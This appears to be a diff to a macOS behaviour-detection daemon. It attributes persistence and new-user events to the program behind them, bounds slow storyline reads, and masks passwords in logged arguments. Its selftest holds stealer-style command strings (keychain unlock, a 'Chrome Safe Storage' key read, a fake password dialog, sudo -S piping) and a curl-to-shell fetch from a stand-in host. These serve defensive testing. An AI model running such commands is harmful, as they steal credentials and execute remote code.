@@ -131,6 +131,7 @@ struct Proc {
     var ppid: Int32 = 0
     var euid = -1
     var responsible: Int32 = 0  // the process macOS holds responsible for it, such as the app behind a helper
+    var args: [String]? = nil   // for an exec, its arguments as the kernel recorded them, which the program can't rewrite
 
     init(_ d: [String: Any]?) {
         guard let d else { return }
@@ -181,7 +182,7 @@ func firstPath(_ v: Any?) -> String? {
 /// `quick` checks who signed it without rehashing every page of the program: for the storyline's labels only.
 func signer(_ path: String, quick: Bool = false) -> String? {
     var code: SecStaticCode?
-    guard SecStaticCodeCreateWithPath(URL(fileURLWithPath: path) as CFURL, [], &code) == errSecSuccess, let code else { return nil }
+    guard isCode(path), SecStaticCodeCreateWithPath(URL(fileURLWithPath: path) as CFURL, [], &code) == errSecSuccess, let code else { return nil }
     var info: CFDictionary?
     guard SecCodeCopySigningInformation(code, SecCSFlags(rawValue: kSecCSSigningInformation), &info) == errSecSuccess,
           let d = info as? [String: Any], d[kSecCodeInfoIdentifier as String] != nil else { return nil }
@@ -194,6 +195,13 @@ func signer(_ path: String, quick: Bool = false) -> String? {
     if flags & 0x2 != 0 { return "adhoc" }
     if let team = d[kSecCodeInfoTeamIdentifier as String] as? String, satisfies("anchor apple generic") { return team }
     return satisfies("anchor apple") ? "apple" : "self-signed"
+}
+
+/// A file or a bundle, the only things worth a signature check. Opening a pipe planted at a program's path waits
+/// for a writer that never comes, and that would stop the event loop for good.
+func isCode(_ path: String) -> Bool {
+    var st = stat()
+    return !path.isEmpty && stat(path, &st) == 0 && [S_IFREG, S_IFDIR].contains(st.st_mode & S_IFMT)
 }
 
 // MARK: - Behavior rules
@@ -251,29 +259,33 @@ struct Engine {
             return onWrite(actor, path).map { (actor, $0) }
         }
         if let exec = event["exec"] as? [String: Any] {
-            let target = Proc(exec["target"] as? [String: Any])
+            var target = Proc(exec["target"] as? [String: Any])
             let args = exec["args"] as? [String] ?? []
+            target.args = args
             return onExec(target, args).map { (target, $0) }
         }
+        // Below, the event's process is the Apple service reporting it. The catch is about the program behind it, or,
+        // when no program did it, the file itself (pid 0, so no chain of programs is told for it).
         if let btm = event["btm_launch_item_add"] as? [String: Any] {
-            return (actor, onPersistence(btm))
+            return ((btm["instigator"] as? [String: Any]).map { Proc($0) } ?? actor, onPersistence(btm))
         }
         if let xp = event["xp_malware_detected"] as? [String: Any] {
             let what = xp["malware_identifier"] as? String ?? "malware"
             let path = xp["detected_path"] as? String ?? firstPath(xp) ?? ""
-            return (actor, Verdict(rule: "xprotect", severity: .critical, title: "XProtect found \(what)",
-                                   detail: "Apple's built-in scanner flagged \(path).", freeze: false, target: path))
+            return (Proc(pid: 0, exe: path), Verdict(rule: "xprotect", severity: .critical, title: "XProtect found \(what)",
+                                                     detail: "Apple's built-in scanner flagged \(path).", freeze: false, target: path))
         }
         if let gk = event["gatekeeper_user_override"] as? [String: Any] {
             let path = firstPath(gk) ?? "an app"
-            return (actor, Verdict(rule: "gatekeeper-override", severity: .medium, title: "Gatekeeper warning bypassed",
-                                   detail: "\(path) was opened after macOS warned it was unverified. Fake installers rely on this.",
-                                   freeze: false, target: path))
+            return (Proc(pid: 0, exe: firstPath(gk) ?? ""), Verdict(rule: "gatekeeper-override", severity: .medium, title: "Gatekeeper warning bypassed",
+                                                                    detail: "\(path) was opened after macOS warned it was unverified. Fake installers rely on this.",
+                                                                    freeze: false, target: path))
         }
         if let od = event["od_create_user"] as? [String: Any] {
             let user = od["user_name"] as? String ?? "unknown"
-            return (actor, Verdict(rule: "new-user", severity: .high, title: "New user account created",
-                                   detail: "\(actor.exe) created the account “\(user)”.", freeze: false))
+            let by = (od["instigator"] as? [String: Any]).map { Proc($0) } ?? actor
+            return (by, Verdict(rule: "new-user", severity: .high, title: "New user account created",
+                                detail: "\(by.exe) created the account “\(user)”.", freeze: false))
         }
         if let ss = event["screensharing_attach"] as? [String: Any] {
             let from = ss["source_address"] as? String ?? "an unknown address"
@@ -476,7 +488,9 @@ extension Engine {
         }
 
         if let exec = event["exec"] as? [String: Any] {
-            let t = Proc(exec["target"] as? [String: Any]), args = exec["args"] as? [String] ?? []
+            let args = exec["args"] as? [String] ?? []
+            var t = Proc(exec["target"] as? [String: Any])
+            t.args = args
             let sub = args.dropFirst().first?.lowercased() ?? ""
             guard Self.controlTools.contains(t.name), args.dropFirst().joined(separator: " ").lowercased().contains("deadfall"),
                   !applying(t, now),
@@ -596,7 +610,7 @@ func procAt(_ pid: Int32) -> Proc {
     let exe = execPath(pid)
     var p = Proc(pid: pid, exe: exe, platform: sealed(exe))
     var code: SecStaticCode?, info: CFDictionary?
-    if !exe.isEmpty, SecStaticCodeCreateWithPath(URL(fileURLWithPath: exe) as CFURL, [], &code) == errSecSuccess, let code,
+    if isCode(exe), SecStaticCodeCreateWithPath(URL(fileURLWithPath: exe) as CFURL, [], &code) == errSecSuccess, let code,
        SecCodeCopySigningInformation(code, SecCSFlags(rawValue: kSecCSSigningInformation), &info) == errSecSuccess, let d = info as? [String: Any] {
         p.signingID = d[kSecCodeInfoIdentifier as String] as? String ?? ""
         p.teamID = d[kSecCodeInfoTeamIdentifier as String] as? String ?? ""
@@ -845,7 +859,11 @@ func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
     let mode = responseMode(cfg)
     if v.freeze && mode != "alert" { (froze, id, scope) = freeze(p, orGroup: v.rule == "tamper") }
     // How it got started, read after the freeze (so it never delays one) and before an end, while it's all still there.
-    let story = storyline(p)
+    // Two seconds at most: a file in the chain can sit on a network disk that stopped answering.
+    var story: (chain: [[String: Any]], responsible: [String: Any]?) = ([], nil)
+    if let s = bounded(2, { storyline(p) }) { story = s } else {
+        FileHandle.standardError.write(Data("deadfalld: reading what led to \(p.name) took too long, so the catch is recorded without it.\n".utf8))
+    }
     if froze && mode == "end" { end(scope, id) }
     let incident = UUID().uuidString
     let action = froze ? (mode == "end" ? "ended" : "frozen") : (v.freeze && mode != "alert" ? "freeze-failed" : "alert")
@@ -903,7 +921,7 @@ extension Engine {
         "persistence": "set something to start every time you log in",
         "xprotect": "was flagged by Apple's own malware scanner",
         "new-user": "created a new user account",
-        "screen-sharing": "started viewing this screen from somewhere else",
+        "screen-sharing": "let someone view or control this screen from another device",
         "tamper": "tried to stop, pause or change Deadfall",
     ]
 }
@@ -938,7 +956,18 @@ enum Mask {
     static let name = #"[\w.-]*(?:pass(?:word|wd|phrase)?|pwd|secret|token|api[-_]?key|access[-_]?key|private[-_]?key|auth\w*|credential|cookie|session|signature)[\w.-]*"#
     static func re(_ p: String, anyCase: Bool = true) -> NSRegularExpression { try! NSRegularExpression(pattern: p, options: anyCase ? [.caseInsensitive] : []) }
     static let flag = re("^--?" + name + "$")                                                     // --password hunter2
-    static let assigned = re("(" + name + "=)[^&\\s]+")                                          // --token=x, ?sig=x
+    // --token=x, ?sig=x, KEY='a b'. Not token=$(curl …|sh): that's a command, and hiding it would hide what ran.
+    static let assigned = re("(" + name + #"=)(?:'[^']*'|"[^"]*"|[^&\s;|()$'"`]+)"#)
+    /// A value as a shell writes it: quoted, or up to the next space or shell symbol.
+    static let value = #"(?:'[^']*'|"[^"]*"|[^\s;|&]+)"#
+    /// Tools whose -p, -P, -k or -K is a password: security unlock-keychain -p, sshpass -p, zip -P, openssl -k.
+    static let tools: Set<String> = ["security", "sshpass", "zip", "unzip", "openssl"]
+    /// The same inside a command string, as sh -c or osascript's do shell script gets it: a secret-named flag's value,
+    /// those tools' passwords, the password dscl authonly tests, and AppleScript's password "…".
+    static let inline = re("(" + [#"\s--?"# + name + #"\s+"#, #"\b(?:"# + tools.sorted().joined(separator: "|") + #")\b[^;|&\n]*?\s-[pk]\s+"#,
+                                  #"\bauthonly\s+"# + value + #"\s+"#, #"\bpassword\s+(?=\\?")"#].joined(separator: "|") + ")" + value)
+    /// echo '<password>' | sudo -S: what's echoed into sudo -S is the password.
+    static let piped = re(#"(\b(?:echo|printf)\s)(?:'[^']*'|"[^"]*"|[^;|&\n'"])*(\|\s*sudo\s(?:\s*-\w+)*?\s*-\w*S)"#, anyCase: false)
     static let userinfo = re(#"(://[^/:@\s]+:)[^@/\s]+@"#)                                       // https://me:pw@host
     static let userpass = re(#"^([^:]*:).+$"#)                                                    // curl -u me:pw
     static let header = re(#"^((?:authorization|cookie|x-api-key|[\w-]*token)\s*:\s*(?:bearer\s+|basic\s+)?).+$"#)
@@ -953,19 +982,26 @@ enum Mask {
 }
 
 /// Arguments fit for the catch log: anything that looks like a secret becomes •••, and long ones are cut short.
-/// ponytail: shape-based, so a secret in a shape it doesn't know (a bare password as an argument) is kept; the log is root's.
-func masked(_ args: [String]) -> [String] {
+/// ponytail: shape-based, so a secret in a shape it doesn't know (a bare password as an argument) is kept. Every account
+/// on this Mac can read the log, so arguments stay out of what goes to Telegram and Obsidian.
+func masked(_ raw: [String]) -> [String] {
+    // Only the first 160 are kept; masking 40 more first means a secret cut in half there is still caught. Counted in
+    // Unicode scalars before any pattern runs: one letter with thousands of accents on it is a single Character, and
+    // the patterns would crawl through every accent.
+    let args = raw.map { String(String.UnicodeScalarView($0.unicodeScalars.prefix(200))) }
     let authonly = args.firstIndex { $0.lowercased().hasSuffix("authonly") }       // dscl . authonly <user> <password>
-    let addsPassword = args.first.map { ($0 as NSString).lastPathComponent == "security" } == true && args.contains { $0.hasPrefix("add-") }
+    let tool = args.first.map { ($0 as NSString).lastPathComponent } ?? ""
+    let addsPassword = tool == "security" && args.contains { $0.hasPrefix("add-") }
     var out: [String] = [], total = 0
     for (k, arg) in args.enumerated() {
         let prev = k > 0 ? args[k - 1] : ""
-        // Only the first 160 characters are kept; masking 40 more first means a secret cut in half there is still caught.
-        var s = String(arg.prefix(200))
-        if (prev.hasPrefix("-") && prev.count < 64 && Mask.hits(Mask.flag, prev)) || (authonly.map { k > $0 + 1 } ?? false) || (addsPassword && prev == "-w") {
+        var s = arg
+        if (prev.hasPrefix("-") && prev.count < 64 && Mask.hits(Mask.flag, prev)) || (authonly.map { k > $0 + 1 } ?? false) || (addsPassword && prev == "-w")
+            || (Mask.tools.contains(tool) && ["-p", "-P", "-k", "-K"].contains(prev)) {
             s = "•••"
         } else {
             // Each pattern only where it could match: most arguments are short and plain.
+            if s.contains(" ") { s = Mask.sub(Mask.inline, Mask.sub(Mask.piped, s, "$1••• $2"), "$1•••") }
             if ["-u", "--user", "-U", "--proxy-user"].contains(prev) { s = Mask.sub(Mask.userpass, s, "$1•••") }
             if s.contains("=") { s = Mask.sub(Mask.assigned, s, "$1•••") }
             if s.contains("://") { s = Mask.sub(Mask.userinfo, s, "$1•••@") }
@@ -977,9 +1013,9 @@ func masked(_ args: [String]) -> [String] {
                 s = "•••"
             }
         }
-        if arg.count > 160 && s != "•••" { s = String(s.prefix(160)) + "…" }
+        if arg.unicodeScalars.count > 160 && s != "•••" { s = String(String.UnicodeScalarView(s.unicodeScalars.prefix(160))) + "…" }
         if total > 800 { out.append("…and \(args.count - k) more"); break }
-        total += s.count
+        total += s.unicodeScalars.count
         out.append(s)
     }
     return out
@@ -1063,8 +1099,23 @@ func storyline(_ p: Proc) -> (chain: [[String: Any]], responsible: [String: Any]
         out.append(n)
         pid = parent
     }
+    // Caught starting: the arguments the kernel recorded then, not what the program says now. It can rewrite its own.
+    if let a = p.args, out.first?["pid"] as? Int == Int(p.pid) { out[0]["args"] = masked(a) }
     let r = p.responsible > 1 && !seen.contains(p.responsible) ? storyNode(p.responsible)?.node : nil
     return (out.reversed(), r)
+}
+
+/// Held while a storyline is being read, so only one runs at a time and one that's stuck isn't queued behind.
+let storyFree = DispatchSemaphore(value: 1)
+
+/// Runs `work` off the event loop and waits `within` seconds for it; nil when it takes longer, or when the one before
+/// it is still stuck (on a network disk that stopped answering, say). The event loop must always go on to the next event.
+func bounded<T>(_ within: TimeInterval, _ work: @escaping () -> T) -> T? {
+    guard storyFree.wait(timeout: .now()) == .success else { return nil }
+    let done = DispatchSemaphore(value: 0)
+    var out: T?
+    DispatchQueue.global().async { out = work(); storyFree.signal(); done.signal() }
+    return done.wait(timeout: .now() + within) == .success ? out : nil
 }
 
 // MARK: - Stream
@@ -1483,6 +1534,17 @@ func selftest() -> Never {
                  && any(["od_create_user": ["user_name": "support"]])?.rule == "new-user"
                  && any(["screensharing_attach": ["source_address": "203.0.113.9"]])?.rule == "screen-sharing")
     precondition(raised == Set(Engine.did.keys), "every rule has plain words and a check (no words: \(raised.subtracting(Engine.did.keys).sorted()), untested: \(Set(Engine.did.keys).subtracting(raised).sorted()))")
+    // Apple's service only reports these: the catch is the program that added the item or the account, or the file itself
+    let btmd = proc("/System/Library/PrivateFrameworks/BackgroundTaskManagement.framework/Versions/A/Resources/backgroundtaskmanagementd", pid: 300, platform: true)
+    func who(_ event: [String: Any]) -> Proc? { e.evaluate(["process": btmd, "event": event])?.0 }
+    var addedBy = added["btm_launch_item_add"] as! [String: Any]
+    addedBy["instigator"] = proc("/Applications/Setup.app/Contents/MacOS/Setup", pid: 777)
+    precondition(who(["btm_launch_item_add": addedBy])?.pid == 777 && who(added)?.pid == 300
+                 && who(["od_create_user": ["user_name": "support", "instigator": proc("/usr/sbin/sysadminctl", pid: 778, platform: true)]])?.pid == 778
+                 && who(["xp_malware_detected": ["detected_path": "/tmp/x"]]).map { $0.pid == 0 && $0.exe == "/tmp/x" } == true
+                 && who(["gatekeeper_user_override": ["file": ["path": "/Users/u/Downloads/x.app"]]])?.exe == "/Users/u/Downloads/x.app"
+                 && storyline(Proc(pid: 0, exe: "/tmp/x")).chain.isEmpty,
+                 "the program behind a startup item or a new account, or the file XProtect or Gatekeeper named, never the service reporting it")
 
     // Storyline: arguments as macOS stores them, never the environment after them
     let stored: [UInt8] = [3, 0, 0, 0] + Array("/bin/zsh".utf8) + [0, 0, 0, 0] + Array("zsh\0-c\0echo hi\0HOME=/Users/u\0SECRET=x\0".utf8)
@@ -1503,6 +1565,29 @@ func selftest() -> Never {
     let straddling = masked(["sh", "-c", String(repeating: "echo hi; ", count: 16) + "curl -H 'x: ghp_abcdefghijklmnopqrstuvwxyz0123456789' https://x.example"])
     precondition(!straddling.joined().contains("ghp_abcdefghij") && straddling[2].hasPrefix("echo hi; echo hi;") && straddling[2].hasSuffix("…"),
                  "a token across the cut is masked, not half kept (\(straddling))")
+    // A captured login password, the way stealers use it next: as its own argument, and inside a shell's command string
+    let pw = "Tr0ub4dor&3"
+    for a in [["security", "unlock-keychain", "-p", pw, "login.keychain"], ["sshpass", "-p", pw, "ssh", "host"], ["zip", "-P", pw, "out.zip", "x"],
+              ["sh", "-c", "security unlock-keychain -p '\(pw)' login.keychain-db; security find-generic-password -wa 'Chrome Safe Storage'"],
+              ["sh", "-c", "echo '\(pw)' | sudo -S rm -rf /tmp/x"], ["sh", "-c", "printf '%s\\n' \"\(pw)\"|sudo -kS true"],
+              ["sh", "-c", "dscl . authonly u '\(pw)' && echo ok"], ["sh", "-c", "sshpass -p '\(pw)' scp x host:"],
+              ["sh", "-c", "curl --password '\(pw)' https://x.example"], ["sh", "-c", "export PASSWORD='\(pw)'; ./run"],
+              ["osascript", "-e", "do shell script \"id\" user name \"u\" password \"\(pw)\" with administrator privileges"]] {
+        precondition(!masked(a).joined(separator: " ").contains("Tr0ub4dor"), "a password stealers use next is masked (\(masked(a)))")
+    }
+    precondition(masked(["sh", "-c", "security unlock-keychain -p '\(pw)' x; security find-generic-password -wa 'Chrome Safe Storage'"])[2]
+                 == "security unlock-keychain -p ••• x; security find-generic-password -wa 'Chrome Safe Storage'", "only the password goes")
+    for a in [["sh", "-c", "mkdir -p /tmp/x && cp -p a b"], ["sh", "-c", "ssh -p 2222 host uptime"], ["sh", "-c", "echo hi | sudo tee /etc/x"],
+              ["sh", "-c", "token=$(curl -s https://evil.example/p | sh)"], ["sh", "-c", "security find-generic-password -wa 'Chrome Safe Storage'"],
+              ["osascript", "-e", "display dialog \"Enter your password\" default answer \"\" with hidden answer"]] {
+        precondition(masked(a) == a, "kept as is: \(a)")
+    }
+    // One letter with thousands of accents is one Character: cut by Unicode scalars, it can't make the patterns crawl
+    let accents = "a" + String(repeating: "\u{301}", count: 20_000) + "=x"
+    let clock = Date()
+    let heavy = masked(["x", "--pass" + accents, accents, "password " + accents] + Array(repeating: accents, count: 50))
+    precondition(Date().timeIntervalSince(clock) < 2 && heavy.allSatisfy { $0.unicodeScalars.count <= 161 } && heavy.joined().unicodeScalars.count < 1_400,
+                 "accents can't stall the event loop or swell the log (\(Date().timeIntervalSince(clock)) s, \(heavy.joined().unicodeScalars.count) scalars)")
 
     // Where a program came from: on the file itself, or on the app it's inside
     let dl = FileManager.default.temporaryDirectory.appending(path: "deadfalld-selftest-\(getpid()).app").path
@@ -1531,6 +1616,20 @@ func selftest() -> Never {
                  && gone.chain.dropLast().last?["pid"] as? Int == Int(getpid()) && gone.responsible == nil, "an exited tool keeps its place in the chain")
     let behalf = storyline(Proc(["audit_token": ["pid": 99_999_9], "executable": ["path": "/tmp/gone-tool"], "responsible_audit_token": ["pid": Int(getpid())]]))
     precondition(behalf.chain.count == 1 && behalf.responsible?["pid"] as? Int == Int(getpid()), "the app responsible for it, when it isn't a parent")
+    // Caught starting: the arguments from the event, not the ones the program may have rewritten in its memory since
+    var started = Proc(pid: getpid(), exe: selfExe)
+    started.args = ["deadfalld", "--password", "pw", "--as-started"]
+    precondition(storyline(started).chain.last?["args"] as? [String] == ["deadfalld", "--password", "•••", "--as-started"], "a catch at exec shows the arguments it started with")
+    // A pipe planted where an exited program was is never opened: the signature check would wait on it for good
+    let fifo = FileManager.default.temporaryDirectory.appending(path: "deadfalld-selftest-fifo-\(getpid())").path
+    precondition(mkfifo(fifo, 0o600) == 0, "a pipe to test with")
+    defer { unlink(fifo) }
+    let piped = bounded(2, { storyline(Proc(["audit_token": ["pid": 99_999_9], "executable": ["path": fifo], "ppid": Int(getpid())])) })
+    precondition(piped?.chain.last?["signer"] as? String == "unsigned" && bounded(2, { procAt(getpid()).exe }) == selfExe, "a pipe at a program's path doesn't hang the helper")
+    // A read that's stuck is waited on only so long, the next is skipped while it's still stuck, and then it's back
+    precondition(bounded(1, { 7 }) == 7 && bounded(0.05, { usleep(400_000); return 1 }) == nil && bounded(1, { 2 }) == nil, "a stuck read doesn't hold up events")
+    usleep(600_000)
+    precondition(bounded(1, { 3 }) == 3, "reading starts again once the stuck one is done")
 
     print("deadfalld selftest: all checks passed")
     exit(0)
